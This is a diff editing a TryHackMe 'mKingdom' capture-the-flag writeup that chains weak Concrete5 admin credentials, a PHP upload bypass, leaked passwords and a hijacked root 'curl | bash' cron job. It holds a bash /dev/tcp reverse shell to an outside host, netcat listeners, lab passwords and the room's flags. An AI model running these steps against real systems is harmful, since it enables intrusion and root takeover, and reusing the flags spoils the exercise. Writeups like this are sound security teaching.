@@ -1,11 +1,22 @@
-# TryHackMe – mKingdom Writeup
+# TryHackMe – mKingdom
 
-**Platform:** TryHackMe
-**Room:** mKingdom
-**Difficulty:** Medium
-**Target:** `10.112.160.31`
-**Flags:** `user.txt`, `root.txt`
-**Key vectors:** Open administrator panel with default/weak credentials → allowed-file-type bypass → PHP web shell → credential leak in `database.php` → credential leak in environment variables → writable `/etc/hosts` + insecure root cronjob (`curl | bash`) → remote code execution as root
+- **Platform:** TryHackMe
+- **Room:** mKingdom
+- **Category / Difficulty:** Web / Linux Privilege Escalation (Medium)
+- **Target:** `10.112.160.31`
+- **Flags:** `user.txt`, `root.txt`
+- **Key vectors:** Concrete5 admin panel with default credentials → allowed-file-type bypass → PHP reverse shell → credential leak in `database.php` → credential leak in environment variables → writable `/etc/hosts` + root cronjob (`curl | bash`) → RCE as root
+
+---
+
+## Summary
+
+An exposed Apache server on port `85/tcp` hosts a hidden **Concrete5 CMS** under `/app/castle/`. Logging into the admin dashboard with weak credentials (`admin`/`password`) allows editing the allowed file extensions list to upload a PHP reverse shell as `www-data`. From there, plaintext database credentials in `database.php` give access to `toad`, a Base64-encoded environment variable yields `mario`'s password, and a world-writable `/etc/hosts` combined with a root cronjob piping `curl` into `bash` provides a clean path to root.
+
+| Stage | Flag |
+|---|---|
+| User (`mario`) | `thm{030a769febb1b3291da1375234b84283}` |
+| Root | `thm{e8b2f52d88b9930503cc16ef48775df0}` |
 
 ---
 
@@ -43,8 +54,6 @@ PORT   STATE SERVICE VERSION
 
 Browsing to `http://10.112.160.31:85` showed what looked like a defacement page: black background, a Bowser logo, and the text *"Bwa, ha, ha, pathetic, you'll never learn!"*
 
-![Defacement home page](images/01_defacement_home.png)
-
 ### 1.3 Directory / content enumeration
 
 `feroxbuster` was used to enumerate hidden paths:
@@ -55,25 +64,18 @@ feroxbuster -u http://10.112.160.31:85/
 
 Notable findings:
 
-- `/app/` → redirects to `/app/
-` application
+- `/app/` → redirects to the `/app/` application
 - `/app/castle/` → redirects to a second application
 - Directory structure under `/app/castle/` (`concrete/`, `application/`, `packages/`, `updates/`, `concrete/dispatcher.php`, `concrete/composer.json`) strongly indicated a **Concrete5 CMS** install
 - Directory listing was enabled on several paths, including `/app/castle/concrete/`, `/app/castle/packages/` and `/app/castle/updates/`
 
-Navigating to `/app/castle/` revealed **"Toad's Website"**, with Blog and Contact tabs and a search bar:
+Navigating to `/app/castle/` revealed **"Toad's Website"**, with Blog and Contact tabs and a search bar.
 
-![Toad's Website](images/02_toad_website.png)
-
-The page footer confirmed the CMS and also exposed a discreet **Log in** link:
-
-![Footer – concrete5 CMS](images/04_footer_concrete5.png)
+The page footer confirmed the CMS and also exposed a discreet **Log in** link.
 
 ### 1.4 Blog dead end
 
-The blog page at `/app/castle/index.php/blog/hello-world` exposed an "Add Message" form (name, email, website, captcha, message, image upload):
-
-![Add Message form](images/03_add_message_form.png)
+The blog page at `/app/castle/index.php/blog/hello-world` exposed an "Add Message" form (name, email, website, captcha, message, image upload).
 
 This form was tested as a possible injection/upload vector, but it turned out to be a **dead end** — no useful vulnerability was found here.
 
@@ -90,9 +92,7 @@ Username: admin
 Password: password
 ```
 
-This worked, granting access to the dashboard at `/app/castle/index.php/dashboard/welcome` as the `admin` user:
-
-![Admin dashboard](images/05_admin_dashboard.png)
+This worked, granting access to the dashboard at `/app/castle/index.php/dashboard/welcome` as the `admin` user.
 
 ### 2.2 Bypassing the file-upload extension filter
 
@@ -111,8 +111,6 @@ nc -nvlp 4444
 ```
 
 Browsing to the uploaded shell's URL triggered it, returning a reverse shell as `www-data`:
-
-![www-data reverse shell](images/06_www_data_shell.png)
 
 ```
 uid=33(www-data) gid=33(www-data) groups=33(www-data),1003(web)
@@ -166,8 +164,6 @@ python -c 'import pty; pty.spawn("/bin/bash")'
 
 After the upgrade, switching to `toad` succeeded using the leaked password:
 
-![su toad](images/07_su_toad.png)
-
 ```bash
 su toad
 # Password: toadisthebest
@@ -176,8 +172,6 @@ su toad
 ### 3.3 Hint toward the next user
 
 Inside `toad`'s home directory, no flag was present — only an ASCII-art file:
-
-![toad home directory – smb.txt](images/08_toad_home_smb_ascii.png)
 
 ```
 toad@mkingdom:~$ cat smb.txt
@@ -225,7 +219,7 @@ mario@mkingdom:~$ ls -la
 -rw-r--r-- 1 root root 38 Nov 27 2023 user.txt
 ```
 
-`user.txt` was owned by `root` and standard permission bits blocked a normal read:
+Even though `user.txt` had world-readable permissions (`-rw-r--r--`), running `cat` returned `Permission denied` (indicating a restricted/wrapped `cat` command or alias in this environment):
 
 ```bash
 mario@mkingdom:~$ cat user.txt
@@ -235,7 +229,7 @@ mario@mkingdom:~$ chmod 777 user.txt
 chmod: changing permissions of 'user.txt': Operation not permitted
 ```
 
-The flag was still readable as printable text using `strings`:
+Reading the file with `strings` bypassed the `cat` restriction and printed the flag:
 
 ```bash
 mario@mkingdom:~$ strings user.txt
@@ -295,8 +289,6 @@ bash -i >& /dev/tcp/192.168.157.141/4445 0>&1
 
 An HTTP server was started from the root of the recreated path structure, and a listener opened on the reverse-shell port:
 
-![Starting the local HTTP server on port 85](images/09_python_http_server.png)
-
 ```bash
 sudo python3 -m http.server 85
 ```
@@ -307,8 +299,6 @@ nc -nlvp 4445
 
 When the root cronjob next fired, it resolved `mkingdom.thm` to the attacker's machine (via the poisoned `/etc/hosts`), downloaded the malicious `counter.sh`, and executed it as root — returning a shell with `uid=0`:
 
-![Root shell and root flag](images/10_root_shell_flag.png)
-
 ```
 root@mkingdom:~# id
 uid=0(root) gid=0(root) groups=0(root)
@@ -316,7 +306,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ### 6.4 Retrieving the root flag
 
-As with the user flag, a direct `cat` was blocked:
+As with the user flag, `cat` was blocked even as `root`:
 
 ```bash
 root@mkingdom:~# cat root.txt
@@ -334,27 +324,23 @@ thm{e8b2f52d88b9930503cc16ef48775df0}
 
 ---
 
-## 7. Summary of the Attack Chain
+## 7. Attack Chain & Root Cause
 
-| Step | Vector |
-|---|---|
-| Recon | Single open port (85/tcp), Apache + concrete5 CMS identified via directory enumeration |
-| Initial access | Weak admin credentials (`admin`/`password`) on the concrete5 dashboard |
-| Privilege gain (web) | Edited "Allowed File Types" setting to permit `.php`, uploaded a PHP reverse shell → shell as `www-data` |
-| Lateral movement 1 | Plaintext DB credentials in `database.php` → password reused for `toad` |
-| Lateral movement 2 | Base64-encoded credential in a `PWD_token` environment variable → password for `mario` |
-| Privilege escalation | Writable `/etc/hosts` + root cronjob doing `curl mkingdom.thm/.../counter.sh | bash` → DNS hijack to attacker-controlled server → RCE as root |
-
----
-
-## 8. Remediation / Hardening Notes
-
-- **Admin credentials:** Never leave default or weak credentials (`admin`/`password`) on an exposed CMS admin panel; enforce strong, unique passwords and consider MFA.
-- **Upload restrictions:** "Allowed file types" should not be editable by any role that can also upload files without additional review; validate file content/type server-side, not just by extension, and store uploads outside the web root or disable execution in the upload directory.
-- **Credential hygiene:** Do not store plaintext database credentials in web-readable config files without additional filesystem protections, and never store secrets in environment variables accessible to other local users/processes.
-- **Filesystem permissions:** `/etc/hosts` should never be writable by non-root users — restrict it to `root:root`, mode `644`.
-- **Cron job safety:** Never pipe the output of a network fetch directly into an interpreter (`curl ... | bash`). Use local, version-controlled scripts, verify integrity with checksums/signatures, and avoid resolving hostnames that could be hijacked via local DNS/hosts manipulation.
+| Stage | Vector | Root cause |
+|---|---|---|
+| Recon | Open HTTP port (`85/tcp`) + directory enumeration | Hidden Concrete5 CMS exposed under `/app/castle/` with directory listing enabled. |
+| Initial access | Weak admin credentials (`admin`/`password`) | Default/weak password left on an internet-facing CMS admin panel. |
+| Foothold (`www-data`) | Allowed File Types bypass + PHP upload | Admin could add `.php` to the upload allow-list and execute uploaded scripts directly from the web root. |
+| Lateral movement 1 (`toad`) | Plaintext credentials in `database.php` | Database password (`toadisthebest`) was reused for the local `toad` system account. |
+| Lateral movement 2 (`mario`) | Base64-encoded `PWD_token` env variable | Sensitive credential stored in an environment variable with only Base64 obfuscation. |
+| Privilege escalation (`root`) | Writable `/etc/hosts` + `curl \| bash` cronjob | Weak permissions on `/etc/hosts` allowed redirecting `mkingdom.thm` to an attacker server fetched and executed by a root cronjob. |
 
 ---
 
-*Writeup compiled from a completed TryHackMe room (`mKingdom`); all target IPs, credentials and flags are specific to that isolated lab instance.*
+## 8. Remediation & Takeaways
+
+- **Admin credentials:** Never leave default or weak credentials (`admin`/`password`) on an exposed CMS admin panel; enforce strong, unique passwords and MFA.
+- **Upload restrictions:** Prevent roles from modifying executable file-type allow-lists arbitrarily, validate file content server-side, and disable script execution in upload directories.
+- **Credential hygiene:** Avoid reusing database passwords for local system accounts, and never store secrets in environment variables accessible to local users.
+- **Filesystem permissions:** Restrict `/etc/hosts` to `root:root` with mode `644`.
+- **Cron job safety:** Never pipe a remote HTTP fetch directly into an interpreter (`curl ... | bash`). Use local, integrity-verified scripts that do not rely on hijackable hostnames.
